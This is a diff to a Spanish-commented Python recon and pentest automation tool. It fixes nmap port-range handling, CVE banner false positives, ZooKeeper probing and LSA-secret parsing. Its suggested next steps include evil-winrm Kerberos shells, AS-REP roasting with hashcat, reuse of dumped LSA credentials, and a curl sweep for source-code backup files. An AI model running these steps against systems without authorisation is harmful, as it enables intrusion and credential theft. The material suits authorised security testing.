@@ -1620,7 +1620,7 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
     (ver _winrm_ntlm_only_indeterminate — 'nxc winrm … -k' fallaría SIEMPRE con 'only support
     NTLM', así que sugerirlo sería un next-step roto), pero evil-winrm SÍ, vía ticket (no hay flujo
     de contraseña propio): impacket-getTGT saca el TGT y evil-winrm lo usa vía KRB5CCNAME + '-r REALM'
-    (evil-winrm no tiene flag '-K'; lee el ticket del env var — HTB Voleur, 'svc_winrm' — y el reloj
+    (la variable sirve en cualquier versión; el flag '-K' solo existe desde evil-winrm 3.9) — y el reloj
     desincronizado puede tumbar el
     AS-REQ con KRB_AP_ERR_SKEW: 'sudo ntpdate' antes lo arregla, igual que en
     _nxc_kerberos_retry_cmd). Puro → testeable sin red."""
@@ -1639,8 +1639,8 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False,
             return (f"{tgt_cmd}   # si falla con KRB_AP_ERR_SKEW (reloj desincronizado): sudo ntpdate {ip}\n"
                     f"export KRB5CCNAME={u}.ccache\n"
                     f"evil-winrm -i {target} -r {dom.upper()}   # shell por WinRM vía Kerberos: evil-winrm "
-                    "lee el ticket de KRB5CCNAME (ya exportado) — NO existe un flag '-K'/'-u' aquí (el "
-                    "principal sale del ticket; NTLM restringido en el DC y nxc winrm no habla Kerberos)")
+                    "lee el ticket de KRB5CCNAME (ya exportado; vale en todas sus versiones) y el principal "
+                    "sale del ticket (NTLM restringido en el DC y nxc winrm no habla Kerberos)")
         return f"evil-winrm -i {ip} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
     if np == "smb":
         if use_krb:
@@ -1737,6 +1737,21 @@ def _parse_ports(s):
             continue
         out.append(int(tok))
     return sorted(dict.fromkeys(out))
+
+
+def _ports_arg(ports):
+    """[80, 443, 8000, 8001, 8002] → '80,443,8000-8002' (sintaxis de 'nmap -p'). Compacta las
+    tiradas consecutivas: un '--port 1-65535' expandido en un solo argumento supera el límite del
+    sistema (~128 KB) y el escaneo moría con 'Argument list too long'. Puro."""
+    nums = sorted(set(ports))
+    parts, i = [], 0
+    while i < len(nums):
+        j = i
+        while j + 1 < len(nums) and nums[j + 1] == nums[j] + 1:
+            j += 1
+        parts += [f"{nums[i]}-{nums[j]}"] if j - i >= 2 else [str(n) for n in nums[i:j + 1]]
+        i = j + 1
+    return ",".join(parts)
 
 
 def _fast_scan_timing(stealth, tunnel, min_rate):
@@ -1843,13 +1858,13 @@ def fast_ports(ip, nmapdir, min_rate, top, stealth=False, source_port=None, port
     if source_port:
         cmd += ["--source-port", str(source_port)]
     if ports:
-        cmd += ["-p", ",".join(map(str, ports))]
+        cmd += ["-p", _ports_arg(ports)]
     else:
         cmd += ["--top-ports", "1000"] if top else ["-p-"]
     cmd.append(ip)
     tag = " [sigiloso, mucho más lento]" if stealth else (" [modo túnel: sin --min-rate, +reintentos]" if tunnel else "")
     if ports:
-        label = f"puerto(s) indicado(s): {','.join(map(str, ports))}"
+        label = f"puerto(s) indicado(s): {_ports_arg(ports)}"
     else:
         label = "top-1000" if top else "todos"
     phase(f"Fase 1 — descubrimiento de puertos ({label}){tag}",
@@ -1869,7 +1884,7 @@ def fast_ports(ip, nmapdir, min_rate, top, stealth=False, source_port=None, port
 def deep_scan(ip, ports, nmapdir, scripts, tag, script_timeout, host_timeout=None,
               stealth=False, source_port=None, hostname=None, tunnel=False):
     prefix = str(nmapdir / tag)
-    cmd = ["nmap", scan_type(), "-sV", "-Pn", "-n", "-p", ",".join(map(str, ports)),
+    cmd = ["nmap", scan_type(), "-sV", "-Pn", "-n", "-p", _ports_arg(ports),
            "--script", ",".join(scripts), "--script-timeout", script_timeout]
     if hostname:
         # Los scripts http-* (http-title, http-enum, http-headers…) mandan el Host:
@@ -2580,7 +2595,7 @@ _BACKUP_EXTS = (".bak", ".old", ".save", ".swp", "~", ".zip", ".tar.gz", ".orig"
 _DYNFILE_RX = re.compile(r"\.(php[0-9]?|aspx?|jspx?|cfm|cgi|pl|py|rb|do|action)$", re.I)
 
 
-def _ffuf_hit_findings(port, hits, max_list=5, partial=None, base_url=None):
+def _ffuf_hit_findings(port, hits, max_list=5, partial=None):
     """Hallazgos a partir de los hits de ffuf de un puerto: antes solo se enseñaban en la tabla
     pasiva de 'Fuzzing web/vhosts' del informe (sin severidad, invisible para Quick Wins /
     Hallazgos accionables) — caso real: ffuf encontró '/retro' (única ruta no trivial del sitio
@@ -2606,20 +2621,40 @@ def _ffuf_hit_findings(port, hits, max_list=5, partial=None, base_url=None):
         int_s = ", ".join(f"/{h['path']}" for h in interesting[:max_list])
         out.append(("media", f"ffuf {port}: {len(interesting)} ruta(s) con pinta interesante — {int_s}"
                              + (" …" if len(interesting) > max_list else "")))
-    # Barrido de copias de respaldo sobre SOLO los ficheros dinámicos hallados (no wordlist×ext): un
-    # index.php.bak / web.config.old / login.aspx~ revela el código fuente y, con él, credenciales de
-    # BD / machineKey / claves de API. Acotado a los primeros ficheros, read-only (curl GET).
-    _dyn = [h.get("path") or "" for h in hits if _DYNFILE_RX.search(h.get("path") or "")]
-    if _dyn:
-        _base = (base_url or f"http://HOST:{port}/").rstrip("/") + "/"
-        _flist = " ".join(shlex.quote(d) for d in _dyn[:6])
-        _exts = " ".join(_BACKUP_EXTS)
-        out.append(("media",
-            f"ffuf {port}: {len(_dyn)} fichero(s) dinámico(s) hallado(s) — barre copias de respaldo "
-            f"(código fuente/credenciales): "
-            f"for f in {_flist}; do for e in {_exts}; do "
-            f"curl -s -o /dev/null -w \"%{{http_code}} {_base}$f$e\\n\" {shlex.quote(_base)}\"$f$e\"; done; done"))
+    # Copias de respaldo de los ficheros dinámicos hallados: el hallazgo solo lo describe; el bucle
+    # lo coloca _set_ffuf_backup_step en los pasos.
+    dyn = [h.get("path") or "" for h in hits if _DYNFILE_RX.search(h.get("path") or "")]
+    if dyn:
+        out.append(("media", f"ffuf {port}: {len(dyn)} fichero(s) dinámico(s) "
+                             f"({', '.join('/' + d for d in dyn[:4])}{' …' if len(dyn) > 4 else ''}) — "
+                             "prueba copias de respaldo (código fuente y credenciales)"))
     return out
+
+
+def _ffuf_backup_cmd(port, hits, base_url):
+    """Bucle curl que busca copias de respaldo de los ficheros dinámicos hallados, o '' si no hay. Puro."""
+    dyn = [h.get("path") or "" for h in hits if _DYNFILE_RX.search(h.get("path") or "")]
+    if not dyn:
+        return ""
+    base = (base_url or f"http://HOST:{port}/").rstrip("/") + "/"
+    files = " ".join(shlex.quote(d) for d in dyn[:6])
+    exts = " ".join(shlex.quote(e) for e in _BACKUP_EXTS)   # '~' sin comillas se expandiría a $HOME
+    return (f"for f in {files}; do for e in {exts}; do curl -sk -o /dev/null "
+            f"-w '%{{http_code}} %{{url_effective}}\\n' {shlex.quote(base)}\"$f$e\"; done; done"
+            f"   # copias de respaldo (ffuf {port})")
+
+
+def _set_ffuf_backup_step(res, port, hits, base_url):
+    """(Re)coloca en los pasos el bucle de copias de respaldo del puerto. En vivo la lista de ficheros
+    crece, así que sustituye al anterior en vez de acumular uno por refresco."""
+    marker = f"# copias de respaldo (ffuf {port})"
+    res["next"] = [c for c in res["next"] if not c.endswith(marker)]
+    res["_cmd_for"] = {k: v for k, v in res.get("_cmd_for", {}).items() if not k.startswith(f"ffuf {port}:")}
+    cmd = _ffuf_backup_cmd(port, hits, base_url)
+    text = next((f for _s, f in res["findings"]
+                 if str(f).startswith(f"ffuf {port}:") and "copias de respaldo" in str(f)), None)
+    if cmd and text:
+        _attach_cmd(res, text, [cmd])
 
 
 class _FuzzLive:
@@ -8384,7 +8419,7 @@ _VERSION_CVES = [
      lambda v: (not _ver_lt(v, "4.87")) and _ver_le(v, "4.91"),
      "CVE-2019-10149", "critica",
      "Exim 4.87-4.91: Return of the WIZard — RCE (local siempre; remoto con config no-default) vía "
-     "dirección de destino manipulada",
+     "dirección de destino manipulada — CANDIDATO: el banner no revela los parches de la distro",
      "searchsploit exim 4.9   # CVE-2019-10149, confirma la versión exacta"),
     # Microsoft RDP BlueKeep (Win7/Server 2008 R2 y anteriores)
     ("rdp-bluekeep", re.compile(r"Windows\s+(?:Server\s+)?(2003|2008(?:\s*R2)?|7|XP)", re.I),
@@ -8545,6 +8580,29 @@ def _cvss_tag(cve):
     return f" · CVSS {score:g}"
 
 
+# Primera revisión de paquete de cada distro que YA trae el parche SIN cambiar el número upstream
+# del banner (USN-6859-1, DSA-5724-1, DSA-4280-1 / base OSV). Sin esto, casi cualquier Linux
+# actualizado salía como 'regreSSHion, RCE' de severidad alta.
+_DISTRO_FIXED = {
+    "openssh-regresshion": {("ubuntu", "8.9p1"): "3ubuntu0.10", ("ubuntu", "9.3p1"): "1ubuntu3.6",
+                            ("ubuntu", "9.6p1"): "3ubuntu13.3", ("ubuntu", "9.7p1"): "7",
+                            ("debian", "9.2p1"): "2+deb12u3", ("debian", "9.7p1"): "7"},
+    "openssh-userenum": {("ubuntu", "6.6p1"): "2ubuntu2.11", ("ubuntu", "7.2p2"): "4ubuntu2.6",
+                         ("ubuntu", "7.6p1"): "4ubuntu0.1", ("debian", "7.4p1"): "10+deb9u4"},
+}
+_DISTRO_REV_RE = re.compile(r"\b(Ubuntu|Debian)[- ](\d[\w.+~]*)")
+
+
+def _distro_patched(rule, version, banner):
+    """True si el banner trae una revisión de distro igual o posterior a la que corrigió `rule`. Puro."""
+    m = _DISTRO_REV_RE.search(banner or "")
+    first = m and _DISTRO_FIXED.get(rule, {}).get((m.group(1).lower(), version))
+    if not first:
+        return False
+    nums = [int(x) for x in re.findall(r"\d+", m.group(2))]
+    return nums >= [int(x) for x in re.findall(r"\d+", first)]
+
+
 def _banner_cves(banner):
     """Cruza un banner (-sV / grab_banner / whatweb) con _VERSION_CVES. Devuelve lista de dicts
     {name, cve, severity, desc, cmd} para hallazgos que casen tanto el producto como el rango de
@@ -8559,7 +8617,7 @@ def _banner_cves(banner):
             continue
         ver = m.group(1) if m.groups() else ""
         try:
-            if in_range(ver):
+            if in_range(ver) and not _distro_patched(name, ver, banner):
                 hits.append({"name": name, "cve": cve, "severity": sev,
                              "desc": desc, "cmd": cmd, "version": ver,
                              "cvss": _cvss_tag(cve)})
@@ -8862,7 +8920,7 @@ _ACL_ABUSE_REF = [
      "steps": [
          "bloodyAD … add uac VICTIMA -f DONT_REQ_PREAUTH   # 1) desactiva la pre-auth de VICTIMA",
          "impacket-GetNPUsers DOM/VICTIMA -no-pass -request -dc-ip DC -format hashcat -outputfile asrep.hash   # 2) pide el AS-REP",
-         "hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (RC4; si el hash es $krb5asrep$18$/$17$ = AES, usa -m 32100)",
+         "hashcat -m 18200 asrep.hash /usr/share/wordlists/rockyou.txt   # 3) crackea offline (RC4; si el hash es $krb5asrep$18$/$17$ = AES, usa -m 32200/32100)",
          "bloodyAD … remove uac VICTIMA -f DONT_REQ_PREAUTH   # 4) LIMPIEZA: restaura la pre-auth",
      ]},
     {"edge": "GenericWrite / GenericAll / AddKeyCredentialLink → Shadow Credentials",
@@ -11018,6 +11076,16 @@ def _robots_paths(body):
     return out
 
 
+def _control_path(path):
+    """Ruta hermana INEXISTENTE con la misma forma (oculta o no, extensión, subruta) que `path`: si
+    también da 403, el 403 es una regla genérica y no prueba que el fichero exista. Puro."""
+    lead = "/" if path.startswith("/") else ""
+    first, sep, rest = path.lstrip("/").partition("/")
+    dot = "." if first.startswith(".") else ""
+    ext = "" if dot else os.path.splitext(first)[1]
+    return f"{lead}{dot}pz{os.urandom(4).hex()}{ext}{sep}{rest}"
+
+
 def fp_web_fast(ip, p, services, host, deep, hostname=None):
     """Mini-recon RÁPIDA de un servicio web: fingerprint de tecnología (whatweb) + lo
     que ya sacó nmap (cabeceras, título, métodos) + comprobaciones de solo lectura
@@ -11125,7 +11193,10 @@ def fp_web_fast(ip, p, services, host, deep, hostname=None):
         hit = _web_file_hit(st, body, rx)
         _step(res, f"GET {url}{path}", hit, f"HTTP {st}" + (("\n" + body[:400]) if hit else ""),
               note=f"comprobar (solo lectura) si está expuesto: {label}")
-        if not hit and st in (401, 403):
+        # server-status da 403 en cualquier Apache por defecto; y si la raíz ya es 401/403 o una
+        # ruta inventada con la misma forma también lo es, no hay indicio de que el fichero exista.
+        if (not hit and st in (401, 403) and status_root not in (401, 403) and "server-status" not in path
+                and _http_get(f"{url}{_control_path(path)}")[0] != st):
             _forbidden_sensitive.append((path, label))
         if hit:
             sev = "alta" if any(k in path for k in ("web.config", ".git", ".env", "elmah", "trace", ".svn", ".hg")) else "media"
@@ -11919,6 +11990,29 @@ def fp_memcached(ip, ports, services, host, deep):
     return res
 
 
+_ZK_REPLY_RE = re.compile(r"zookeeper\.version=|Zookeeper version:|clientPort=|SessionTracker|"
+                          r"Sessions with Ephemerals|^Environment:", re.M)
+
+
+def _zk_ask(ip, port, word):
+    """Manda un 'four-letter word' y lee hasta que el servidor cierre (tope 64 KB)."""
+    buf = b""
+    try:
+        with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
+            s.settimeout(6)
+            s.connect((ip, port))
+            s.sendall(word.encode() + b"\n")
+            while len(buf) < 65536:
+                chunk = s.recv(8192)
+                if not chunk:
+                    break
+                buf += chunk
+    except OSError as e:
+        if not buf:
+            return f"error: {e}"
+    return buf.decode("latin-1", "replace")
+
+
 def fp_zookeeper(ip, ports, services, host, deep):
     """Apache ZooKeeper (2181/tcp): coordinación distribuida. Por defecto NO autentica y responde
     a los comandos de 4 letras ('four-letter words'): 'envi' filtra el entorno (user.home, java.*,
@@ -11934,18 +12028,10 @@ def fp_zookeeper(ip, ports, services, host, deep):
                           ("srvr", "versión y modo del servidor"),
                           ("conf", "configuración del servicio"),
                           ("dump", "sesiones y nodos efímeros")):
-            try:
-                with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as s:
-                    s.settimeout(6)
-                    s.connect((ip, port))
-                    s.sendall(flw.encode() + b"\n")
-                    data = s.recv(8192).decode("latin-1", "replace")
-            except OSError as e:
-                data = f"error: {e}"
-            # 'not in the whitelist' = el comando existe pero está vetado (ZK endurecido): no es un OK
-            # de volcado, pero confirma que hay un ZooKeeper vivo escuchando.
-            whitelisted_off = "whitelist" in data.lower()
-            ok = bool(data) and "error:" not in data[:6] and not whitelisted_off
+            data = _zk_ask(ip, port, flw)
+            # Solo cuenta una respuesta con forma de ZooKeeper: 'not in the whitelist' es un ZK
+            # endurecido y cualquier otra cosa en 2181 no prueba nada.
+            ok = bool(_ZK_REPLY_RE.search(data))
             got_any = got_any or ok
             _step(res, f"{flw} @ {ip}:{port} (socket, four-letter word)", ok, data[:2000], note=note)
         if got_any:
@@ -14752,6 +14838,18 @@ def _parse_nxc_sam(out):
     return accounts
 
 
+# Formas de cuenta que secretsdump pone delante de un secreto en claro. Solo las conocidas admiten
+# espacios: sin esto, '| Question: …' (preguntas de seguridad) o un hexdump con ':' acababan como
+# credencial y se probaban contra todos los servicios.
+_LSA_ACCOUNT_RE = re.compile(
+    r"^(?:\(Unknown User\)|NT (?:AUTHORITY|SERVICE)\\[^\\:|]+|[^\s\\:|]+\\[^\\:|]+|[^\s:|]+)$", re.I)
+
+
+def _lsa_loginable(user):
+    """False para etiquetas con contraseña pero sin cuenta utilizable ('(Unknown User)', 'NT …'). Puro."""
+    return user != "(Unknown User)" and not user.upper().startswith("NT ")
+
+
 def _parse_nxc_lsa(out):
     """Extrae secretos de un volcado LSA de nxc ('--lsa'), SEPARADOS por tipo — crítico para
     no confundir hashes con contraseñas (un volcado real mezcla ambos en líneas con el mismo
@@ -14825,8 +14923,8 @@ def _parse_nxc_lsa(out):
         # autologon y servicios _SC_ sin resolver), 'NT AUTHORITY\LocalService:<pw>', etc. Y la
         # contraseña de ASPNET se formatea 'ASPNET: <pw>' (espacio tras ':') → .strip() quita ese
         # espacio inicial para no reutilizar una contraseña malformada.
-        if ":" in payload:
-            user, secret = payload.split(":", 1)
+        user, sep, secret = payload.partition(":")
+        if sep and secret.strip() and _LSA_ACCOUNT_RE.match(user.replace("\x00", "")):
             if _hashish.match(secret):
                 machine.append(payload.replace("\x00", ""))   # hash de un usuario (raro en LSA) → trátalo como secreto, no password
             else:
@@ -16335,9 +16433,13 @@ def _dump_lsa(res, base_cmd, shown_base, ip, p, pool):
     for user, secret in lsa["creds"]:
         _lsa_ct = (f"LSA: credencial en texto claro encontrada — «{user}:{secret}»   # probarla en otros servicios (--creds-file)")
         res["findings"].append(("critica", _lsa_ct))
-        _attach_cmd(res, _lsa_ct, [_loot_reuse_cmd(user, secret, ip, note="credencial en claro de LSA secrets")])
+        _who, _note = ((user, "credencial en claro de LSA secrets") if _lsa_loginable(user) else
+                       ("USUARIO", "la contraseña no trae cuenta usable: pon aquí un usuario (vigila el bloqueo)"))
+        _attach_cmd(res, _lsa_ct, [_loot_reuse_cmd(_who, secret, ip, note=_note)])
     if pool is not None:
         for user, secret in lsa["creds"]:
+            if not _lsa_loginable(user):
+                continue
             bare = re.split(r"[\\/]", user)[-1]   # 'INLANEFREIGHT\\tpetty' → 'tpetty'
             _pool_add(pool, bare, secret, False)
     # MSCache v2 / DCC2: crackeable offline, NO al pool (no es PtH ni contraseña).
@@ -16812,7 +16914,7 @@ _KRB_ETYPE_RE = re.compile(r"\$krb5(asrep|tgs)\$(\d+)\$")
 # con -m 13100 (RC4). Mapa confirmado en la doc de hashcat.
 _HASHCAT_ROAST_MODES = {
     ("tgs", "23"): "13100", ("tgs", "17"): "19600", ("tgs", "18"): "19700",
-    ("asrep", "23"): "18200", ("asrep", "17"): "32100", ("asrep", "18"): "32100",
+    ("asrep", "23"): "18200", ("asrep", "17"): "32100", ("asrep", "18"): "32200",
 }
 
 
@@ -25389,8 +25491,10 @@ def run_one(ip, name, args, folder=None):
                     if wfpr is not None:
                         _ffp = f"ffuf {p['port']}:"
                         wfpr["findings"] = [fnd for fnd in wfpr["findings"] if not str(fnd[1]).startswith(_ffp)]
-                        _wbase = f"{web_scheme(p)}://{ip}:{p['port']}/"
-                        wfpr["findings"].extend(_ffuf_hit_findings(p["port"], hits_now, partial=live.partial, base_url=_wbase))
+                        wfpr["findings"].extend(_ffuf_hit_findings(p["port"], hits_now, partial=live.partial))
+                        # Mismo destino que ffuf (vhost/hostname si lo hay, no siempre la IP).
+                        _set_ffuf_backup_step(wfpr, p["port"], hits_now,
+                                              f"{web_scheme(p)}://{extra_dom or ip}:{p['port']}/")
                     _write_report(preliminary=True, quiet=True)   # informe en vivo: crece mientras ffuf corre
                     return hits_now
 
@@ -26121,8 +26225,8 @@ def main():
     # peor que no pasarlos (el operador cree que probó credenciales y no probó ninguna).
     for _ca, _cf in (("-U/--user-list", args.user_list), ("-P/--pass-list", args.pass_list),
                      ("--creds-file", args.creds_file)):
-        if _cf and not Path(_cf).is_file():
-            err(f"{_ca} {_cf}: la ruta no existe o no es un fichero — abortando (sin esto la fase de "
+        if _cf and (not os.path.exists(_cf) or os.path.isdir(_cf)):
+            err(f"{_ca} {_cf}: la ruta no existe o es un directorio — abortando (sin esto la fase de "
                 "credenciales no probaría nada). Corrige la ruta o quita el flag."); return 1
 
     specs = []
